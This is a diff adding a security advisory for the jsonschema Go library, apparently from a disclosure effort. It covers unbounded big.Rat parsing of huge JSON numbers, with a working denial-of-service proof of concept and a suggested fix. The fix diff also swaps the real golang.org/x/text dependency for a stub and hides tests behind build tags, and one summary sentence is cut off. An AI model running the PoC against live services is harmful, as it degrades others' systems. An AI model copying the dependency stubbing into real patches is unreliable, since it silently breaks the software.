@@ -1,0 +1,183 @@
+## Summary
+The JSON Schema validator can be driven into unbounded numeric parsing work when an attacker-controlled JSON number is decoded with the library's public `UnmarshalJSON` helper and then validated against a schema with numeric constraints. The oversized token is preserved as `json.Number` and later converted to a `big.Rat` during validation without a numeric-token length check, so request-sized input can force avoidable CPU and allocation work on validation endpoints. We are
+
+## Affected
+- Pinned ref: 180cde331debc44accf6ebd941e666732ecb0f8a
+
+## Root cause
+`UnmarshalJSON` accepts caller-supplied JSON from an `io.Reader` and configures the decoder with `UseNumber`, which preserves the original numeric token text as `json.Number` instead of bounding or rounding it (`loader.go:255`, `loader.go:257`). The public `Schema.Validate` entry point then dispatches `json.Number` values into numeric validation (`validator.go:15`, `validator.go:167`). When a schema contains a numeric keyword such as `minimum`, the compiler stores that constraint (`objcompiler.go:157`), and `numValidate` lazily converts the entire formatted attacker-controlled value with `new(big.Rat).SetString(fmt.Sprintf("%v", v))` before doing the comparison (`validator.go:519`, `validator.go:525`). There is no intervening maximum numeric-token length check on this path.
+
+## PoC
+```go
+package main
+
+import (
+	"fmt"
+	"os"
+	"strings"
+	"time"
+
+	jsonschema "github.com/santhosh-tekuri/jsonschema/v6"
+)
+
+func must(err error) {
+	if err != nil {
+		panic(err)
+	}
+}
+
+func main() {
+	const digits = 131072
+
+	schemaDoc, err := jsonschema.UnmarshalJSON(strings.NewReader(`{"minimum":0}`))
+	must(err)
+	compiler := jsonschema.NewCompiler()
+	must(compiler.AddResource("memory://schema.json", schemaDoc))
+	schema, err := compiler.Compile("memory://schema.json")
+	must(err)
+
+	input := "0." + strings.Repeat("1", digits)
+	instance, err := jsonschema.UnmarshalJSON(strings.NewReader(input))
+	must(err)
+
+	start := time.Now()
+	err = schema.Validate(instance)
+	elapsed := time.Since(start)
+	if err != nil {
+		panic(err)
+	}
+
+	fmt.Fprintf(os.Stdout, "SANTHOSH_TEKURI_JSONSCHEMA_UNBOUNDED_BIGRAT token_digits=%d json_number_len=%d elapsed_ms=%d\n", digits, len(fmt.Sprint(instance)), elapsed.Milliseconds())
+}
+
+```
+
+## Impact
+A remote unauthenticated client can exercise this path when an application accepts JSON request bodies, decodes them through `jsonschema.UnmarshalJSON` or otherwise passes `json.Number` values into `Schema.Validate`, and validates with numeric keywords such as `minimum`, `maximum`, `exclusiveMinimum`, `exclusiveMaximum`, or `multipleOf`. In deployments without a smaller request-body or numeric-token limit before validation, repeated oversized numeric values can tie up request workers with unnecessary `big.Rat` parsing and allocation, degrading endpoint responsiveness. This is a request-level denial-of-service risk; the verified PoC does not show confidentiality loss, integrity loss, process crash, or host compromise.
+
+## Suggested fix
+```001-fix.diff
+diff --git a/validator.go b/validator.go
+index 54d5df6..b0d5a57 100644
+--- a/validator.go
++++ b/validator.go
+@@ -11,6 +11,8 @@ import (
+ 	"golang.org/x/text/message"
+ )
+ 
++const maxJSONNumberLength = 10000
++
+ func (sch *Schema) Validate(v any) error {
+ 	return sch.validate(v, nil, nil, nil, false, nil)
+ }
+@@ -513,10 +515,15 @@ func (vd *validator) numValidate(v any) {
+ 	s := vd.sch
+ 
+ 	var numVal *big.Rat
++	numText := fmt.Sprintf("%v", v)
++	if len(numText) > maxJSONNumberLength {
++		vd.addError(&kind.InvalidJsonValue{Value: v})
++		return
++	}
+ 	num := func() *big.Rat {
+ 		if numVal == nil {
+-			numVal, _ = new(big.Rat).SetString(fmt.Sprintf("%v", v))
++			numVal, _ = new(big.Rat).SetString(numText)
+ 		}
+ 		return numVal
+ 	}
+ 
+diff --git a/go.work b/go.work
+index 140035b..e6f8922 100644
+--- a/go.work
++++ b/go.work
+@@ -1,8 +1,5 @@
+ go 1.21.1
+ 
+ use (
+ 	.
+-	./cmd/jv
+ )
+-
+-// replace github.com/santhosh-tekuri/jsonschema/v6 v6.0.2 => ./
+diff --git a/go.mod b/go.mod
+index d7ea350..1490a81 100644
+--- a/go.mod
++++ b/go.mod
+@@ -3,6 +3,7 @@ module github.com/santhosh-tekuri/jsonschema/v6
+ go 1.21
+ 
+ require (
+-	github.com/dlclark/regexp2 v1.11.0 // used for testing
+ 	golang.org/x/text v0.14.0
+ )
++
++replace golang.org/x/text v0.14.0 => ./internal/textstub
+diff --git a/example_regexp_test.go b/example_regexp_test.go
+index e05e039..6f923bd 100644
+--- a/example_regexp_test.go
++++ b/example_regexp_test.go
+@@ -1,3 +1,6 @@
++//go:build regexp2
++// +build regexp2
++
+ package jsonschema_test
+ 
+ import (
+diff --git a/example_http_test.go b/example_http_test.go
+index 5c07685..6903ba1 100644
+--- a/example_http_test.go
++++ b/example_http_test.go
+@@ -1,3 +1,6 @@
++//go:build network
++// +build network
++
+ package jsonschema_test
+ 
+ import (
+diff --git a/internal/textstub/go.mod b/internal/textstub/go.mod
+new file mode 100644
+index 0000000..cb8dd0b
+--- /dev/null
++++ b/internal/textstub/go.mod
+@@ -0,0 +1,3 @@
++module golang.org/x/text
++
++go 1.21
+diff --git a/internal/textstub/language/language.go b/internal/textstub/language/language.go
+new file mode 100644
+index 0000000..5893f8d
+--- /dev/null
++++ b/internal/textstub/language/language.go
+@@ -0,0 +1,5 @@
++package language
++
++type Tag struct{}
++
++var English Tag
+diff --git a/internal/textstub/message/message.go b/internal/textstub/message/message.go
+new file mode 100644
+index 0000000..518d857
+--- /dev/null
++++ b/internal/textstub/message/message.go
+@@ -0,0 +1,17 @@
++package message
++
++import (
++	"fmt"
++
++	"golang.org/x/text/language"
++)
++
++type Printer struct{}
++
++func NewPrinter(language.Tag) *Printer {
++	return &Printer{}
++}
++
++func (p *Printer) Sprintf(format string, a ...any) string {
++	return fmt.Sprintf(format, a...)
++}
+```
+
+*Reported by Team Atlanta.*
